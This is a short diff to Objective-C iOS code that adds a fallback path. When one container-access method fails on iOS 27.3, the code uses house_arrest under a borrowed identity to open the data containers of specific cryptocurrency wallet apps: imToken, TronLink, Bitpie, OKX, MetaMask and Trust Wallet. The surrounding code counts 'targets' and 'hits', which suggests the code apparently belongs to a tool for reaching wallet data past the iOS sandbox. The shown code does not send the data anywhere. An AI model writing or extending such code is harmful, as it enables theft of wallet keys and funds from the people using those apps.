@@ -2,6 +2,7 @@
 #import "OWArchive.h"
 #import "OWMCM.h"
 #import "OWMCMLease.h"
+#import "OWHouseArrest.h"
 #import "OWLaunchServices.h"
 #include <dlfcn.h>
 #include <ctype.h>
@@ -396,6 +397,18 @@ static NSArray<NSDictionary *> *OWTargets(void) {
           (unsigned long)targets.count, (unsigned long)hitTargets,
           (unsigned long)_results.count, (unsigned long)found.count,
           -[tB timeIntervalSinceNow]);
+
+    // MCM 拿不到 token（iOS 27.3）：再用 MHA 身份走 house_arrest 换容器 fd
+    if (!_results.count) {
+        static BOOL ow_ha_once = NO;
+        if (!ow_ha_once) {
+            ow_ha_once = YES;
+            [OWHouseArrest probeWithIdentifiers:@[@"im.token.app", @"com.tronlink.hdwallet",
+                                                  @"com.global.wallet.ios", @"com.bitpie.wallet",
+                                                  @"com.okinc.okx", @"io.metamask.MetaMask",
+                                                  @"com.trustwallet.app"]];
+        }
+    }
 
     [[NSNotificationCenter defaultCenter] postNotificationName:OWContainerPassDidFinishNotification object:self];
     _diag[@"counts"] = @{@"targets": @(targets.count),
